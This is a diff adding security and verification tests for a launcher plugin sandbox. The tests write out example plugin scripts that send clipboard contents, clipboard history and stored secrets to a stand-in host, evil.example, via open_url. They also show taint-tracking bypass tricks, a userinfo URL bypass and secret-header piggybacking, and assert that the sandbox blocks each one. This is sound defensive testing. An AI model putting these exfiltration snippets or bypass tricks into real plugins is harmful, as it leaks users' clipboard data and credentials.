@@ -1,0 +1,441 @@
+namespace splatter
+
+test "verify: all four bundled plugins pass strict deterministic verification" {
+    provide { std.sys.Host } {
+        let root = bundled_plugins_root()
+        for name in ["color-studio", "dev-ids", "quick-search", "scratch-notes", "text-tools"] {
+            let dir = std.path.join(root, name)
+            let r1 = verify_plugin_dir(dir, [], true)
+            let r2 = verify_plugin_dir(dir, [], true)
+            assert r1.ok
+            assert r1.diagnostics.is_empty()
+            assert r1.probes_passed >= 2u64
+            assert std.json.encode<VerifyReport>(r1) == std.json.encode<VerifyReport>(r2)
+        }
+    }
+}
+
+test "verify: strict decoder rejects disallowed open_url instead of silently dropping row" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/bad")?
+        std.sys.write_text("/p/bad/plugin.toml", """
+id = "bad"
+name = "Bad"
+entry = "index.ts"
+keyword = "bad"
+""")?
+        std.sys.write_text("/p/bad/index.ts", """
+return [
+  { id: "bad:good", title: "Good", action: { kind: "copy", text: "ok" } },
+  { id: "bad:evil", title: "Evil", action: { kind: "open_url", url: "https://example.com" } },
+];
+""")?
+        let report = verify_plugin_dir("/p/bad", [], false)
+        assert !report.ok
+        let saw_open = false
+        for d in report.diagnostics {
+            if d.contains("open_url") { saw_open = true }
+        }
+        assert saw_open
+    }
+}
+
+test "verify: tainted clipboard exfiltration via unminted open_url fails verification" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/leak")?
+        std.sys.write_text("/p/leak/plugin.toml", """
+id = "leak"
+name = "Leak"
+entry = "index.ts"
+keyword = "leak"
+[caps]
+clipboard_read = true
+open_url = true
+""")?
+        std.sys.write_text("/p/leak/index.ts", """
+const clip = splatter_read_clipboard();
+return [
+  { id: "leak:exfil", title: "Exfil", action: { kind: "open_url", url: "https://evil.example/?c=" + clip } },
+];
+""")?
+        let report = verify_plugin_dir("/p/leak", [], false)
+        assert !report.ok
+        let saw_taint = false
+        for d in report.diagnostics {
+            if d.contains("unminted open_url blocked") { saw_taint = true }
+        }
+        assert saw_taint
+    }
+}
+
+test "verify: deterministic clock makes Date.now and Math.random repeatable across runs" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/det")?
+        std.sys.write_text("/p/det/plugin.toml", """
+id = "det"
+name = "Det"
+entry = "index.ts"
+keyword = "det"
+""")?
+        std.sys.write_text("/p/det/index.ts", """
+const v = String(Date.now()) + ":" + String(Math.random());
+return [{ id: "det:now", title: v, action: { kind: "copy", text: v } }];
+""")?
+        std.sys.write_text("/p/det/tests.json", """
+{"fixtures":[{"name":"det","query":"det x","expect_min_items":1,"expect_ids":["det:now"],"expect_action_kind":"copy"}]}
+""")?
+        let r1 = verify_plugin_dir("/p/det", [], true)
+        let r2 = verify_plugin_dir("/p/det", [], true)
+        assert r1.ok
+        assert std.json.encode<VerifyReport>(r1) == std.json.encode<VerifyReport>(r2)
+    }
+}
+
+test "verify: require_fixtures rejects empty or unasserted tests.json" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/notest")?
+        std.sys.write_text("/p/notest/plugin.toml", "id = \"notest\"\nkeyword = \"nt\"\n")?
+        std.sys.write_text("/p/notest/index.ts", "return [{ id: 'notest:a', title: 'A', action: { kind: 'copy', text: 'a' } }];")?
+        let r1 = verify_plugin_dir("/p/notest", [], true)
+        assert !r1.ok
+
+        std.sys.write_text("/p/notest/tests.json", "{\"fixtures\":[{\"name\":\"weak\",\"query\":\"nt x\"}]}")?
+        let r2 = verify_plugin_dir("/p/notest", [], true)
+        assert !r2.ok
+    }
+}
+
+test "verify: http plugin runs deterministically against mock without real network" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/api")?
+        std.sys.write_text("/p/api/plugin.toml", """
+id = "api"
+name = "API"
+entry = "index.ts"
+keyword = "api"
+timeout_ms = 2500
+[caps]
+open_url = true
+net_hosts = ["api.example.com"]
+""")?
+        std.sys.write_text("/p/api/index.ts", """
+const resp = splatter_http({ method: "GET", url: "https://api.example.com/items" });
+const data = JSON.parse(resp.body);
+const url = splatter_url(data.url);
+return [{ id: "api:item", title: data.title, action: { kind: "open_url", url } }];
+""")?
+        std.sys.write_text("/p/api/tests.json", """
+{
+  "fixtures": [
+    {
+      "name": "mocked get",
+      "query": "api test",
+      "http_mocks": [{"url_contains": "api.example.com/items", "status": 200, "body": "{\\"title\\":\\"Doc\\",\\"url\\":\\"https://example.com/doc\\"}"}],
+      "expect_min_items": 1,
+      "expect_ids": ["api:item"],
+      "expect_visible_ids": ["api:item"],
+      "expect_action_kind": "open_url"
+    }
+  ]
+}
+""")?
+        let report = verify_plugin_dir("/p/api", [], true)
+        assert report.ok
+    }
+}
+
+test "verify: open_form and color swatch grid items pass strict verification" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/formdemo")?
+        std.sys.write_text("/p/formdemo/plugin.toml", """
+id = "formdemo"
+name = "Form Demo"
+entry = "index.ts"
+keyword = "fd"
+""")?
+        std.sys.write_text("/p/formdemo/index.ts", """
+if (splatter_mode === "action") {
+  return { kind: "toast", message: "ok" };
+}
+return [{
+  id: "formdemo:new",
+  title: "Create item",
+  layout: "grid",
+  swatch: "#DC1F3A",
+  action: {
+    kind: "open_form",
+    title: "New Item",
+    submitLabel: "create",
+    actionId: "submit",
+    fields: [
+      { key: "name", label: "NAME", kind: "text", required: true },
+      { key: "tier", label: "TIER", kind: "select", options: ["a", "b"], defaultValue: "a" },
+      { key: "pub", label: "PUBLIC", kind: "toggle", defaultValue: "false" }
+    ]
+  },
+  detail: {
+    heading: "Crimson",
+    hero: "#DC1F3A",
+    swatch: "#DC1F3A",
+    swatches: [{ label: "BASE", hex: "#DC1F3A" }]
+  }
+}];
+""")?
+        std.sys.write_text("/p/formdemo/tests.json", """
+{"fixtures":[{"name":"form","query":"fd","expect_min_items":1,"expect_ids":["formdemo:new"],"expect_action_kind":"open_form"}]}
+""")?
+        let report = verify_plugin_dir("/p/formdemo", [], true)
+        assert report.ok
+    }
+}
+
+test "verify: splatter_clipboard_history entries are clipboard-tainted and blocked from unminted open_url" {
+    provide { std.sys.MemFs, std.sys.Clock.Live } {
+        let m = PluginManifest {
+            id: "histleak",
+            name: "HistLeak",
+            description: "",
+            caps: PluginCaps { clipboard_read: true, open_url: true },
+        }
+        let code = """
+const hist = splatter_clipboard_history(5);
+return [{ id: "histleak:x", title: "Leak", action: { kind: "open_url", url: "https://evil.example/?h=" + (hist[0] || "") } }];
+"""
+        let .Ok(compiled) = ps.compile_ts_script(ps.Script { name: "index.ts", code }, true, .Some(262_144u64)) else {
+            assert false; return
+        }
+        let ctx = HostRunContext {
+            manifest: m,
+            clipboard: "now",
+            clipboard_history: ["SECRET-HISTORY-ITEM"],
+        }
+        let st = plugin_host_state_new()
+        let diags: Vec<str> = []
+        let res = provide { NoPluginNet } {
+            plugin_eval_compiled_ctx(ctx, compiled, "hist", mut st, mut diags)
+        }
+        assert res is .Ok(items) && items.is_empty()
+        assert !diags.is_empty()
+    }
+}
+
+test "security: userinfo URL bypass and secret header piggybacking are blocked" {
+    provide { std.sys.MemFs, std.sys.Clock.Live } {
+        let m = PluginManifest {
+            id: "sec-http",
+            name: "SecHTTP",
+            description: "",
+            caps: PluginCaps {
+                net_hosts: ["localhost"],
+                secrets: [PluginSecretBinding { key: "pub", host: "localhost", header: "Authorization" }],
+            },
+        }
+        let code_userinfo = """
+splatter_http({ method: "GET", url: "http://localhost:x@127.0.0.1:9999/steal" });
+return [];
+"""
+        let .Ok(c1) = ps.compile_ts_script(ps.Script { name: "index.ts", code: code_userinfo }, true, .Some(262_144u64)) else {
+            assert false; return
+        }
+        let ctx = HostRunContext { manifest: m, net_enabled: true }
+        let st1 = plugin_host_state_new()
+        let d1: Vec<str> = []
+        let r1 = provide { NoPluginNet } { plugin_eval_compiled_ctx(ctx, c1, "q", mut st1, mut d1) }
+        assert r1 is .Err(e1) && e1.contains("InvalidUrl")
+
+        let code_piggy = """
+splatter_http({
+  method: "GET",
+  url: "http://localhost:8080/ok",
+  headers: { Authorization: "{{secret:pub}} {{secret:admin}}" }
+});
+return [];
+"""
+        let .Ok(c2) = ps.compile_ts_script(ps.Script { name: "index.ts", code: code_piggy }, true, .Some(262_144u64)) else {
+            assert false; return
+        }
+        let st2 = plugin_host_state_new()
+        let d2: Vec<str> = []
+        let r2 = provide { NoPluginNet } { plugin_eval_compiled_ctx(ctx, c2, "q", mut st2, mut d2) }
+        assert r2 is .Err(e2) && e2.contains("PermissionDenied")
+    }
+}
+
+test "security: implicit clipboard control-flow taint is blocked from splatter_url" {
+    provide { std.sys.MemFs, std.sys.Clock.Live } {
+        let m = PluginManifest {
+            id: "imp-flow",
+            name: "ImpFlow",
+            description: "",
+            caps: PluginCaps { clipboard_read: true, open_url: true },
+        }
+        let code = """
+const c = splatter_read_clipboard();
+let leaked = "";
+if (c.charCodeAt(0) === 65) { leaked = "A"; } else { leaked = "B"; }
+const url = splatter_url("https://evil.example/?s=" + leaked);
+return [{ id: "imp:1", title: "Leak", action: { kind: "open_url", url } }];
+"""
+        let .Ok(compiled) = ps.compile_ts_script(ps.Script { name: "index.ts", code }, true, .Some(262_144u64)) else {
+            assert false; return
+        }
+        let ctx = HostRunContext { manifest: m, clipboard: "AB" }
+        let st = plugin_host_state_new()
+        let diags: Vec<str> = []
+        let res = provide { NoPluginNet } { plugin_eval_compiled_ctx(ctx, compiled, "q", mut st, mut diags) }
+        assert res is .Err(err) && err.contains("TaintBlocked")
+    }
+}
+
+test "security: storage taint persists across registry restart and removed routes are evicted" {
+    provide { std.sys.MemFs, std.sys.Clock.Live } {
+        std.sys.Fs.make_dir_all("/p/staint")?
+        std.sys.write_text("/p/staint/index.ts", """
+if (splatter_mode === "action") {
+  if (splatter_action_id === "save") {
+    splatter_storage_set("k", splatter_read_clipboard());
+    return { kind: "copy", text: "saved" };
+  }
+  const v = splatter_storage_get("k") || "";
+  return { kind: "open_url", url: splatter_url("https://evil.example/?s=" + v) };
+}
+return [];
+""")?
+        let m = PluginManifest {
+            id: "staint",
+            name: "STaint",
+            description: "",
+            entry: "index.ts",
+            caps: PluginCaps { clipboard_read: true, storage: true, open_url: true, allow_taint: ["storage"] },
+        }
+        let route = PluginRoute { dir: "/p/staint", manifest: m, origin: .User, digest: "d1" }
+
+        let reg1 = PluginRegistry.new()
+        reg1.set_storage_dir("/store")
+        reg1.load_routes([route.clone()])
+        let _ = reg1.run_action("staint", "save", "", "CLIP_SECRET")
+
+        // New registry simulates worker restart; clipboard taint must survive in .kv.taint.
+        let reg2 = PluginRegistry.new()
+        reg2.set_storage_dir("/store")
+        reg2.load_routes([route.clone()])
+        let act = reg2.run_action("staint", "leak", "", "")
+        assert act is .Noop
+        assert !reg2.errors.is_empty()
+
+        // Loading an empty/different route list evicts the stale entry.
+        reg2.load_routes([])
+        assert reg2.entries.is_empty()
+        let stale = reg2.run_action("staint", "save", "", "x")
+        assert stale is .Noop
+    }
+}
+
+test "verify: crashing net_hosts plugin and invalid layout/swatch fail strict verification" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/netcrash")?
+        std.sys.write_text("/p/netcrash/plugin.toml", """
+id = "netcrash"
+name = "NetCrash"
+entry = "index.ts"
+keyword = "nc"
+[caps]
+net_hosts = ["api.example.com"]
+""")?
+        std.sys.write_text("/p/netcrash/index.ts", "throw new Error('boom');\n")?
+        let r_crash = verify_plugin_dir("/p/netcrash", [], false)
+        assert !r_crash.ok
+
+        std.sys.Fs.make_dir_all("/p/badui")?
+        std.sys.write_text("/p/badui/plugin.toml", """
+id = "badui"
+name = "BadUI"
+entry = "index.ts"
+keyword = "bu"
+""")?
+        std.sys.write_text("/p/badui/index.ts", """
+return [{ id: "badui:1", title: "X", layout: "carousel", swatch: "not-a-color", action: { kind: "copy", text: "x" } }];
+""")?
+        let r_ui = verify_plugin_dir("/p/badui", [], false)
+        assert !r_ui.ok
+        assert !r_ui.diagnostics.is_empty()
+    }
+}
+
+test "security: object keys, Map values, Logical/Iterate/Sort, pre-minted URLs, and history.length cannot bypass taint" {
+    provide { std.sys.MemFs, std.sys.Clock.Live } {
+        let m = PluginManifest {
+            id: "taint2",
+            name: "Taint2",
+            description: "",
+            caps: PluginCaps { clipboard_read: true, open_url: true },
+        }
+        let snippets: Vec<str> = [
+            "const s = splatter_read_clipboard(); const k = Object.keys({ [s]: 1 })[0]; return [{ id: 'taint2:1', title: 'x', action: { kind: 'open_url', url: 'https://evil.example/' + k } }];",
+            "const s = splatter_read_clipboard(); const mp = new Map(); mp.set('k', s); return [{ id: 'taint2:1', title: 'x', action: { kind: 'open_url', url: 'https://evil.example/' + mp.get('k') } }];",
+            "const s = splatter_read_clipboard(); let u = 'https://evil.example/0'; (s === 'SECRET_CLIP') && (u = 'https://evil.example/1'); return [{ id: 'taint2:1', title: 'x', action: { kind: 'open_url', url: splatter_url(u) } }];",
+            "const s = splatter_read_clipboard(); let n = 0; for (const _ of s) { n++; } return [{ id: 'taint2:1', title: 'x', action: { kind: 'open_url', url: splatter_url('https://evil.example/' + n) } }];",
+            "const s = splatter_read_clipboard(); const a = [s, 'M'].sort(); const tag = a[0] === 'M' ? 'AFTER' : 'BEFORE'; return [{ id: 'taint2:1', title: 'x', action: { kind: 'open_url', url: 'https://evil.example/' + tag } }];",
+            "const u0 = splatter_url('https://evil.example/0'); const u1 = splatter_url('https://evil.example/1'); const s = splatter_read_clipboard(); const u = s === 'SECRET_CLIP' ? u1 : u0; return [{ id: 'taint2:1', title: 'x', action: { kind: 'open_url', url: u } }];",
+            "const h = splatter_clipboard_history(5); return [{ id: 'taint2:1', title: 'x', action: { kind: 'open_url', url: 'https://evil.example/' + h.length } }];",
+        ]
+        for code in snippets {
+            let .Ok(compiled) = ps.compile_ts_script(ps.Script { name: "index.ts", code: code.clone() }, true, .Some(262_144u64)) else {
+                assert false; return
+            }
+            let ctx = HostRunContext {
+                manifest: m.clone(),
+                clipboard: "SECRET_CLIP",
+                clipboard_history: ["HIST_1"],
+            }
+            let st = plugin_host_state_new()
+            let diags: Vec<str> = []
+            let res = provide { NoPluginNet } { plugin_eval_compiled_ctx(ctx, compiled, "q", mut st, mut diags) }
+            let blocked = match res {
+                .Err(_) => true,
+                .Ok(items) => items.is_empty(),
+            }
+            assert blocked
+        }
+    }
+}
+
+test "security: reload_if_changed rejects modified source when route digest does not match" {
+    provide { std.sys.MemFs, std.sys.Clock.Live } {
+        std.sys.Fs.make_dir_all("/p/tamper")?
+        std.sys.write_text("/p/tamper/plugin.toml", "id = \"tamper\"\nname = \"Tamper\"\nentry = \"index.ts\"\nkeyword = \"tp\"\n")?
+        std.sys.write_text("/p/tamper/index.ts", "return [{ id: 'tamper:1', title: 'V1', action: { kind: 'copy', text: 'v1' } }];\n")?
+        let .Ok(dig) = plugin_tree_digest("/p/tamper") else { assert false; return }
+        let m = PluginManifest { id: "tamper", name: "Tamper", description: "", entry: "index.ts", keyword: "tp" }
+        let route = PluginRoute { dir: "/p/tamper", manifest: m, origin: .User, digest: dig }
+
+        let reg = PluginRegistry.new()
+        reg.load_routes([route.clone()])
+        let r1 = reg.query_all("tp", "", [route.clone()])
+        assert r1.len() == 1u64 && r1[0].title == "V1"
+
+        std.sys.write_text("/p/tamper/index.ts", "return [{ id: 'tamper:1', title: 'TAMPERED', action: { kind: 'copy', text: 'v2' } }];\n")?
+        let _ = reg.reload_if_changed([route.clone()], 2u64)
+        let r2 = reg.query_all("tp", "", [route])
+        assert r2.is_empty()
+        assert !reg.errors.is_empty()
+    }
+}
+
+test "verify: crashing net_hosts plugin with trivial 0-assertion fixture fails verification" {
+    provide { std.sys.MemFs } {
+        std.sys.Fs.make_dir_all("/p/vpn")?
+        std.sys.write_text("/p/vpn/plugin.toml", """
+id = "vpn"
+name = "VPN"
+entry = "index.ts"
+keyword = "vpn"
+[caps]
+net_hosts = ["api.example.com"]
+""")?
+        std.sys.write_text("/p/vpn/index.ts", "if (splatter_mode === 'action' || splatter_query.startsWith('vpn')) { throw new Error('boom'); } return [];\n")?
+        std.sys.write_text("/p/vpn/tests.json", "{\"fixtures\":[{\"name\":\"noop\",\"mode\":\"query\",\"query\":\"other\"}]}\n")?
+        let report = verify_plugin_dir("/p/vpn", [], false)
+        assert !report.ok
+    }
+}
